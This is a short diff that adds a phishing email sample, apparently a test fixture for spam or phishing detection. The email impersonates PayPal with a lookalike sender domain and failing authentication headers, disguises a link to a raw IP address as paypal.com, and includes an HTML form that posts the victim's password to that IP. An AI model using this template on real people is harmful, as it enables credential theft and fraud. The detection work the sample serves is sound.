@@ -1,0 +1,10 @@
+From: "PayPal Security" <support@paypa1-secure.xyz>
+Reply-To: helpdesk@mail-recovery.top
+Return-Path: <bounce@bulk-sender.net>
+Subject: Urgent: verify your account within 24 hours
+Authentication-Results: mx.example.com; spf=fail; dkim=none; dmarc=fail
+Content-Type: text/html
+
+<html><body><p>Your account is suspended. Confirm your password immediately.</p>
+<a href="http://185.22.14.9/login">www.paypal.com/verify</a>
+<form action="http://185.22.14.9/post"><input name="pw"></form></body></html>
